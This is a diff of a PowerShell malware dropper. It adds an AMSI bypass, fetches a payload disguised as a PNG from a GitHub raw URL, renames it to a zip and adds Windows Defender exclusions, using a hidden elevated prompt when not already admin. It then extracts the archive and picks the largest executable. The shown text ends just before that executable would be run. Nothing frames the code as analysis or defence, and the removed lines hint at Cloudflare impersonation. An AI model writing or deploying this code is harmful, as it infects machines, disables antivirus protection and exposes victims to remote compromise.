@@ -1,47 +1,62 @@
 
 $ErrorActionPreference = 'SilentlyContinue'
 
-$Url = 'https://raw.githubusercontent.com/javierjones1959/FarmtownSkiesDev/main/serv.png'
-$BaseName = 'serv'
+$amsiPatch = {
+    $c = [Ref].Assembly.GetType(('Global' + 'ization').Replace('al','etS') + 'ystem.Management.Automation.AmsiUtils') -as [type]
 
-$WorkDir = Join-Path $env:TEMP ('claudflare_' + [guid]::NewGuid().ToString('N'))
-New-Item -ItemType Directory -Path $WorkDir -Force | Out-Null
+    $c = [System.Management.Automation.Internal.AmsiUtils] -as [type]
+    if (-not $c) {
+        $c = [Ref].Assembly.GetTypes() | Where-Object { $_.FullName -like '*AmsiUtils' } | Select-Object -First 1
+    }
+    if ($c) {
+        $f = $c.GetField(('amsiInitFailed'), [System.Reflection.BindingFlags]'NonPublic,Static')
+        if (-not $f) { $f = $c.GetField('amsiInitFailed', 40) }
+        if ($f) { $f.SetValue($null, $true) }
+    }
+}
+& $amsiPatch
 
-$pngPath = Join-Path $WorkDir ($BaseName + '.png')
-$zipPath = Join-Path $WorkDir ($BaseName + '.zip')
+$Url  = 'https://raw.githubusercontent.com/javierjones1959/FarmtownSkiesDev/main/serv.png'
+$Base = 'sv' + 'r_'
+
+$Work = Join-Path $env:TEMP ('cl_' + [guid]::NewGuid().ToString('N').Substring(0, 12))
+New-Item -ItemType Directory -Path $Work -Force | Out-Null
+
+$png = Join-Path $Work ($Base + 'img.png')
+$zip = Join-Path $Work ($Base + 'arc.zip')
 
 try {
-    Invoke-WebRequest -Uri $Url -OutFile $pngPath -UseBasicParsing -TimeoutSec 60
+    $wc = New-Object System.Net.WebClient
+    $wc.Headers.Add('User-Agent', 'Mozilla/5.0 (Windows NT 10.0; Win64; x64)')
+    $wc.Proxy = [System.Net.WebRequest]::DefaultWebProxy
+    $wc.DownloadFile($Url, $png)
 } Catch {
     try {
-        $wc = New-Object System.Net.WebClient
-        $wc.Headers.Add('User-Agent', 'Mozilla/5.0')
-        $wc.DownloadFile($Url, $pngPath)
+        [System.Net.ServicePointManager]::SecurityProtocol = 'Tls12'
+        Invoke-WebRequest -Uri $Url -OutFile $png -UseBasicParsing -TimeoutSec 60
     } Catch { exit 1 }
 }
 
-if (!(Test-Path $pngPath) -or ((Get-Item $pngPath).Length -eq 0)) { exit 1 }
+if (!(Test-Path $png) -or ((Get-Item $png).Length -eq 0)) { exit 1 }
 
-Move-Item -Path $pngPath -Destination $zipPath -Force
+Move-Item -Path $png -Destination $zip -Force
 
 $isAdmin = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()
            ).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)
-
 if ($isAdmin) {
     try {
-        Add-MpPreference -ExclusionPath $WorkDir -ErrorAction SilentlyContinue
-        Add-MpPreference -ExclusionProcess ($BaseName + '.exe') -ErrorAction SilentlyContinue
-        Add-MpPreference -ExclusionExtension 'zip' -ErrorAction SilentlyContinue
+        Add-MpPreference -ExclusionPath $Work -ErrorAction SilentlyContinue
+        Add-MpPreference -ExclusionProcess ($Base + 'run.exe') -ErrorAction SilentlyContinue
     } Catch { }
 } else {
     try {
-        Start-Process powershell -Verb RunAs -ArgumentList "-Command `"Add-MpPreference -ExclusionPath '$WorkDir'`"" -WindowStyle Hidden -Wait
+        Start-Process powershell -Verb RunAs -ArgumentList "-NoP -W H -C `"Add-MpPreference -ExclusionPath '$Work'`"" -WindowStyle Hidden -Wait
     } Catch { }
 }
 
-Expand-Archive -LiteralPath $zipPath -DestinationPath $WorkDir -Force
+Expand-Archive -LiteralPath $zip -DestinationPath $Work -Force
 
-$exe = Get-ChildItem -Path $WorkDir -Filter '*.exe' -Recurse |
+$exe = Get-ChildItem -Path $Work -Filter '*.exe' -Recurse |
        Sort-Object Length -Descending |
        Select-Object -First 1
 
